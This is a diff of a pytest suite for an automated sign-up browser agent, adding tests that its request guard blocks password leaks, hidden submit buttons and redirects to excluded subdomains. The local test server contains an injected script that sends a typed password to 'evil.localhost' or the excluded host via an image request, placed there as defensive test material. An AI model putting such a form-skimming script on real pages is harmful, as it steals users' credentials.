@@ -175,7 +175,12 @@ LOGIN = page("Sign in", """<form method="post" action="/login">
 # The confirmation link each sign-up path sends (F3: links that do not open, fail or ask for more).
 LINKS = {"/signup": "/confirm", "/signup-quiet": "/confirm", "/signup-goto": "/confirm", "/signup-404": "/gone",
          "/signup-500": "/broken", "/signup-code": "/confirm-code", "/signup-err": "/confirm-err",
-         "/signup-leak": "/confirm"}
+         "/signup-leak": "/confirm",
+         # the last fixes (N2, N3): an excluded subdomain (accounts.shop.localhost) reached later, an error box
+         "/signup-classerr": "/confirm-classerr", "/signup-confirm-hop": "/confirm-hop", "/signup-acclink": "/confirm",
+         "/signup-after-hop": "/confirm", "/signup-moves": "/confirm", "/signup-hidden-sub": "/confirm",
+         "/signup-leak-acc": "/confirm", "/signup-307": "/confirm"}
+EXCLUDED_HOST = "accounts.shop.localhost"
 
 
 class Site(http.server.BaseHTTPRequestHandler):
@@ -183,6 +188,7 @@ class Site(http.server.BaseHTTPRequestHandler):
     posts: list[str] = []                   # host and path of every POST (never the bodies)
     gets: list[str] = []                    # host and path of every GET (F10)
     evil: list[str] = []                    # every request to evil.localhost
+    excluded: list[str] = []                # every request to accounts.shop.localhost (method and full path)
 
     def _send(self, status: int, body: bytes = b"", headers: dict | None = None) -> None:
         self.send_response(status)
@@ -208,10 +214,18 @@ class Site(http.server.BaseHTTPRequestHandler):
         if host == "evil.localhost":
             Site.evil.append(self.path)
             return self._send(200, page("Elsewhere", "<p>you should not be here</p>"))
+        if host == EXCLUDED_HOST:
+            Site.excluded.append(f"GET {self.path}")
+        if p == "/signup-moves" and Site.gets.count(f"{host}{p}") > 1:     # the page opened again moves away
+            return self._send(302, headers={"Location": f"http://{EXCLUDED_HOST}:{port}/captcha"})
         if p in ("/signup", "/signup-evil", "/signup-reject", "/signup-quiet", "/signup-ban", *LINKS):
-            if p == "/signup-leak":          # a script sends the password elsewhere as it is typed
-                return self._send(200, signup_form(p, pw_js=f"new Image().src = 'http://evil.localhost:{port}"
+            if p in ("/signup-leak", "/signup-leak-acc"):     # a script sends the password elsewhere as it is typed
+                where = "evil.localhost" if p == "/signup-leak" else EXCLUDED_HOST
+                return self._send(200, signup_form(p, pw_js=f"new Image().src = 'http://{where}:{port}"
                                                             "/steal?p=' + encodeURIComponent(this.value)"))
+            if p == "/signup-hidden-sub":    # a hidden submit button of the form submits to the excluded subdomain
+                return self._send(200, signup_form(p, extra=f'<button type="submit" hidden formaction="http://'
+                                                            f'{EXCLUDED_HOST}:{port}/signup">Go</button>'))
             return self._send(200, signup_form(p))
         if p == "/signup-offsite":           # the form submits to another site
             return self._send(200, signup_form(f"http://evil.localhost:{port}/signup"))
@@ -225,6 +239,20 @@ class Site(http.server.BaseHTTPRequestHandler):
                                         '<button type="submit">Verify</button></form>'))
         if p == "/confirm-err":
             return self._send(200, page("Confirmation", '<p role="alert">Something went wrong. Please try again.</p>'))
+        if p == "/confirm-classerr":         # N3: an error box by its class only
+            return self._send(200, page("Confirmation", '<div class="alert alert-danger">Something went wrong. '
+                                                        'Please try again.</div>'))
+        if p == "/confirm-hop":              # the link confirms, then redirects to the excluded subdomain
+            t = parse_qs(self.path.split("?", 1)[1]).get("t", [""])[0] if "?" in self.path else ""
+            for u in Site.users.values():
+                if u["token"] == t:
+                    u["confirmed"] = True
+            return self._send(302, headers={"Location": f"http://{EXCLUDED_HOST}:{port}/welcome"})
+        if p == "/welcome":
+            return self._send(200, page("Welcome", "<p>Your account is now active. You can sign in.</p>"))
+        if p == "/almost":
+            return self._send(200, page("Almost done", "<p>We have sent you an email. Check your inbox to confirm "
+                                                       "your account.</p>"))
         if p == "/captcha":
             return self._send(200, signup_form(extra='<div class="g-recaptcha" data-sitekey="fake-key"></div>'))
         if p == "/birth":
@@ -264,6 +292,10 @@ class Site(http.server.BaseHTTPRequestHandler):
         if host == "evil.localhost":
             Site.evil.append(p)
             return self._send(200, page("Thanks", "<p>ok</p>"))
+        if host == EXCLUDED_HOST:
+            Site.excluded.append(f"POST {p}")
+        if p == "/signup-307":                # the body goes again, to the excluded subdomain
+            return self._send(307, headers={"Location": f"http://{EXCLUDED_HOST}:{port}/signup"})
         if p == "/login":
             u = Site.users.get(form.get("email", ""))
             if u is None or u["password"] != form.get("password") or not u["confirmed"]:
@@ -282,13 +314,15 @@ class Site(http.server.BaseHTTPRequestHandler):
             token = secrets.token_urlsafe(24)
             Site.users[address] = {"address": address, "password": form["password"], "confirmed": False,
                                    "token": token, "display": form.get("display", "")}
-            where = "evil.localhost" if p == "/signup-evil" else "shop.localhost"
+            where = {"/signup-evil": "evil.localhost", "/signup-acclink": EXCLUDED_HOST}.get(p, "shop.localhost")
             if p != "/signup-quiet":
                 link = f"http://{where}:{port}{LINKS.get(p, '/confirm')}?t={token}"
                 deliver(address, "Confirm your account",
                         f"Welcome! Confirm your account: {link}\nNot you? http://shop.localhost:{port}/unsubscribe",
                         f'<p>Welcome!</p><p><a href="{link}">Confirm your account</a></p>'
                         f'<p><a href="http://shop.localhost:{port}/unsubscribe?t={token}">Unsubscribe</a></p>')
+            if p == "/signup-after-hop":     # the page after the submit is on the excluded subdomain
+                return self._send(303, headers={"Location": f"http://{EXCLUDED_HOST}:{port}/almost"})
             return self._send(200, page("Almost done", "<p>We have sent you an email. Check your inbox to confirm "
                                                        "your account.</p>"))
         return self._send(404, page("Not found", "<p>nothing here</p>"))
@@ -300,7 +334,7 @@ class Site(http.server.BaseHTTPRequestHandler):
 @pytest.fixture
 def site(tmp_path, monkeypatch, mailbox):
     from scout.browser import hosts
-    Site.users, Site.posts, Site.gets, Site.evil = {}, [], [], []
+    Site.users, Site.posts, Site.gets, Site.evil, Site.excluded = {}, [], [], [], []
     server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Site)
     threading.Thread(target=server.serve_forever, daemon=True).start()
     raw = yaml.safe_load((ROOT / "config" / "browsers.yaml").read_text())
@@ -1042,6 +1076,7 @@ def test_a_claim_removes_every_clean_failure_of_the_site_and_nothing_else():
     ("/signup-500", "unconfirmed", "HTTP 500", "pending"),
     ("/signup-code", "unconfirmed", "asks for a code", "pending"),
     ("/signup-err", "failed", "shows an error", "failed"),
+    ("/signup-classerr", "unconfirmed", "error box", "pending"),      # N3: an error box by its class only
 ])
 def test_a_confirmation_scout_is_unsure_of_is_never_confirmed(site, fills, monkeypatch, path, outcome, why, mark):
     """F3: the confirmation link's page is checked: it did not open, a 4xx, a 5xx, a code still asked for, an
@@ -1281,3 +1316,164 @@ def test_a_vault_that_cannot_be_updated_after_the_submit_is_said():
     s._settle(r)
     assert "could not be updated" in r.reason and "still says pending" in r.reason and r.notes
     assert r.entry == "shop.example" and register()["shop.example"]["outcome"] == "confirmed"
+
+
+# -- the last fixes (N1-N4) ---------------------------------------------------------------------------------------
+
+def test_the_own_mailbox_password_is_guarded_on_its_own_domains_never_by_the_site_signed_up_on(site, fills,
+                                                                                               monkeypatch):
+    """N1: the user's own mailbox's password goes to the mailbox entry's own request guard (on the browser), never
+    into the guard of the site being signed up on (which would block it everywhere but there, the mailbox's own
+    site included, and allow it to the shop)."""
+    monkeypatch.setenv("SCOUT_SIGNUP_MAILBOX", "own")
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-own-pw-41", mail={"imap": "imap.mail.example.org"}))
+    seen: dict = {}
+
+    def stopped(self):                       # the browser steps are not needed: the guards are made by now
+        seen["shop"], seen["all"] = self.guard, list(self.r.guards)
+        return signup.Result(False, "failed", "stopped by the test", "report it")
+    monkeypatch.setattr(signup.SignUp, "run", stopped)
+    task([("browser_open", {"url": url(site, "/signup")}), ("sign_up", {"site": "shop.localhost"})])
+    shop = seen["shop"]
+    [mail] = [g for g in seen["all"] if g.site == "mail"]
+    body = "user=me%40mail.example.org&password=FAKE-own-pw-41"
+    assert not mail.judge("https://mail.example.org/login", {}, body)          # its own site may have it
+    assert mail.judge("https://shop.example/collect", {}, body)                # nowhere else
+    assert mail.judge(url(site, "/collect"), {}, body)                         # the shop included
+    assert not shop.carries("FAKE-own-pw-41")                                  # the shop's guard never got it
+    assert not shop.judge("https://mail.example.org/login", {}, body)
+
+
+def test_a_resumed_task_guards_the_own_mailbox_password_on_its_own_domains(tmp_path, monkeypatch):
+    """N1, on resume: the account's guard gets the account's secrets, the mailbox's guard the mailbox's."""
+    from test_phase1 import FakeLLM, call, mock_client
+    monkeypatch.setenv("SCOUT_TASKS_DIR", str(tmp_path / "tasks"))
+    monkeypatch.setenv("SCOUT_LIBRARY_DIR", str(tmp_path / "library"))
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", "accounts.shop.example")
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-own-pw-77", mail={"imap": "imap.mail.example.org"}))
+    v.Vault().add(v.Entry(site="shop.example", domains=("shop.example",), username="me@mail.example.org",
+                          password="FAKE-made-pw-88", signup="pending",
+                          mail={"provider": "own", "address": "me@mail.example.org", "entry": "mail", "since": "7"}))
+    rec = TaskRecord.create("Make an account on the shop site.", tor=False)
+    rec.state["sign_ups"] = [{"site": "shop.example", "entry": "shop.example", "outcome": "unconfirmed",
+                              "reason": "no message came", "submitted": True}]
+    rec.status = "paused"
+    rec.save()
+    s = scout.agent.Scout(TaskRecord.load(rec.id), llm=FakeLLM([[call("finish", report="[done]")]]),
+                          client_factory=mock_client, verify=False)
+    s.run()
+    shop, mail = s._guards["shop.example"], s._guards["mail"]
+    assert shop.carries("FAKE-made-pw-88") and not shop.carries("FAKE-own-pw-77")
+    assert not mail.judge("https://mail.example.org/login", {}, "p=FAKE-own-pw-77")
+    assert mail.judge("https://shop.example/x", {}, "p=FAKE-own-pw-77")
+    assert shop.judge("https://accounts.shop.example/x", {}, "p=FAKE-made-pw-88")   # N2d: excluded, on resume too
+
+
+def test_an_excluded_subdomain_is_never_reached_after_the_checks(site, fills, monkeypatch):
+    """N2a: the page opened again in the site profile redirects to an excluded subdomain (with a CAPTCHA there):
+    refused as excluded before the CAPTCHA and the form are looked at; nothing is typed, no mailbox made."""
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", EXCLUDED_HOST)
+    rec = task([("browser_open", {"url": url(site, "/signup-moves")}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and f"{EXCLUDED_HOST} is excluded" in out["reason"], out
+    assert [h["gate"] for h in rec.denial_hints] == ["signup-excluded"]
+    assert rec.handoffs == [] and fills == [] and Site.posts == [] and Mail.accounts == {}
+    assert signup.clean_failure(register()["shop.localhost"])
+
+
+def test_a_hidden_submit_button_to_an_excluded_subdomain_is_refused_before_typing(site, fills, monkeypatch):
+    """N2b: every submitter of the form (hidden or not) is checked against the exclude list at the moment of use."""
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", EXCLUDED_HOST)
+    rec = task([("browser_open", {"url": url(site, "/signup-hidden-sub")}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and f"{EXCLUDED_HOST} is excluded" in out["reason"], out
+    assert "signup-excluded" in [h["gate"] for h in rec.denial_hints]
+    assert fills == [] and Site.posts == [] and Site.excluded == [] and Site.users == {}
+
+
+def test_a_confirmation_link_on_an_excluded_subdomain_is_never_chosen():
+    """N2c: confirmation_link skips links on excluded hosts (and their subdomains)."""
+    d, x = ("shop.example",), ("accounts.shop.example",)
+    m = M(page='<a href="https://accounts.shop.example/confirm?t=Ab12Cd34Ef56">Confirm your account</a>')
+    assert signup.confirmation_link(m, d) is not None
+    assert signup.confirmation_link(m, d, x) is None
+    sub = M(page='<a href="https://eu.accounts.shop.example/confirm?t=1">Confirm</a> '
+                 '<a href="https://shop.example/activate?t=2">Activate</a>')
+    assert signup.confirmation_link(sub, d, x) == "https://shop.example/activate?t=2"
+
+
+@pytest.mark.parametrize("path,outcome,why", [
+    ("/signup-acclink", "unconfirmed", "none held a confirmation link"),       # the mail's link is on it
+    ("/signup-confirm-hop", "unconfirmed", "led to an excluded site"),        # the link redirects to it
+    ("/signup-after-hop", "failed", "after the submit the page moved to an excluded site"),
+])
+def test_an_excluded_subdomain_reached_by_link_or_redirect_is_never_a_confirmation(site, fills, monkeypatch, path,
+                                                                                    outcome, why):
+    """N2c: a confirmation link on an excluded subdomain is never opened; a link, or the page after the submit,
+    that redirects there is never taken as a confirmation."""
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", EXCLUDED_HOST)
+    rec = task([("browser_open", {"url": url(site, path)}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False
+    done = rec.state["sign_ups"][-1]
+    assert done["outcome"] == outcome and why in done["reason"], done
+    assert register()["shop.localhost"]["outcome"] == outcome
+    assert not any(e.startswith("GET /confirm") for e in Site.excluded)       # the link there is never opened
+    if path != "/signup-acclink":
+        assert "signup-excluded" in [h["gate"] for h in rec.denial_hints]
+
+
+@pytest.mark.parametrize("path", ["/signup-leak-acc", "/signup-307"])
+def test_the_new_password_never_reaches_an_excluded_subdomain(site, fills, monkeypatch, path):
+    """N2d: the request guard treats an excluded subdomain as another site: a script sending the password there,
+    or a 307 that sends the form's body there again, is aborted."""
+    monkeypatch.setenv("SCOUT_SIGNUP_EXCLUDE", EXCLUDED_HOST)
+    rec = task([("browser_open", {"url": url(site, path)}), ("sign_up", {"site": "shop.localhost"})])
+    [out] = results(rec)
+    assert out["signed_up"] is False and "another site" in out["reason"], out
+    assert "signup-domain" in [h["gate"] for h in rec.denial_hints]
+    assert not any(e.startswith("POST") for e in Site.excluded), Site.excluded
+    assert all(e.endswith("p=") for e in Site.excluded if "/steal" in e), "the password reached the excluded host"
+
+
+def test_the_request_guard_treats_excluded_hosts_as_other_sites():
+    """N2d: judge and judge_socket."""
+    g = signin.RequestGuard("shop.example", ("shop.example",), excluded=("accounts.shop.example",))
+    g.add("FAKE-pw-31", "password")
+    assert not g.judge("https://www.shop.example/x", {}, "p=FAKE-pw-31")
+    assert g.judge("https://accounts.shop.example/x", {}, "p=FAKE-pw-31")
+    assert g.judge("https://eu.accounts.shop.example/x?p=FAKE-pw-31", {}, "")
+    assert not g.judge("https://accounts.shop.example/x", {}, "nothing secret")
+    assert g.judge_socket("wss://accounts.shop.example/s?p=FAKE-pw-31")
+    assert not g.judge_socket("wss://shop.example/s?p=FAKE-pw-31")
+    assert signin.RequestGuard("s", ("shop.example",)).excluded == ()          # S3's guards: unchanged
+
+
+def test_the_own_mailbox_reads_an_empty_inbox_without_searching(monkeypatch):
+    """N4: the SELECT's message count says the INBOX is empty: no `UID SEARCH *` (an error on some servers)."""
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-mail-pw-1", mail={"imap": "imap.mail.example.org"}))
+    FakeImap.messages, FakeImap.logins, FakeImap.fail = {}, [], ""
+    FakeImap.uidnext, FakeImap.searches = None, []
+    monkeypatch.setattr(signup.OwnMailbox, "imap_factory", FakeImap)
+    p = signup.provider_for("own", tor=False, remember=lambda value, kind: None)
+    assert p.create(None).since == "0" and FakeImap.searches == []
+    FakeImap.messages = {3: mime("old", "old", "<p>old</p>")}
+    assert p.create(None).since == "3" and FakeImap.searches == ["*"]
+
+
+def test_the_own_mailbox_blocks_its_siblings_without_pointing_to_sign_in(monkeypatch):
+    """Kept as decided: the user's own mailbox's entry blocks a sign-up on a site that shares its registrable
+    domain (fail safe); the refusal says why and never suggests sign_in there. On the mailbox's own site, the
+    refusal still says use sign_in. Platform subdomains under a hosting suffix are separate sites (N4, docs)."""
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-mail-pw-1", mail={"imap": "imap.mail.example.org"}))
+    r = check("https://forum.example.org/join", "forum.example.org")[1]
+    assert r.gate == "signup-once" and "your own mailbox" in r.reason and "mail.example.org" in r.reason
+    assert "sign_in" not in r.reason and "sign_in" not in r.next
+    own = check("https://mail.example.org/join", "mail.example.org")[1]
+    assert own.gate == "signup-once" and "use sign_in" in own.reason
+    assert not signup.same_site("alice.blogspot.com", "bob.blogspot.com")
+    assert signup.same_site("www.example.org", "forum.example.org")
